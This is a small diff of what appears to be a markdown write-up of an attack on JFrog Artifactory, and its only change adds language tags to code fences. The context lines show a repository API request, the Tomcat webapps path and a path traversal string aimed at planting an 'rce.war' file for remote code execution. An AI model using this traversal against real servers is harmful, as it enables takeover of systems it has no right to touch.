@@ -29,7 +29,7 @@ Authorization: Basic <base64_credentials>
 
 Confirm rewrite setting:
 
-```
+```http
 GET /artifactory/api/repositories/<repo-key> HTTP/1.1
 ```
 
@@ -41,7 +41,7 @@ Default: `/opt/jfrog/artifactory/app/artifactory/tomcat/webapps/`
 
 Traversal sequence from temp dir:
 
-```
+```text
 ../../../../../../../../../../../../../opt/jfrog/artifactory/app/artifactory/tomcat/webapps/rce.war
 ```
 
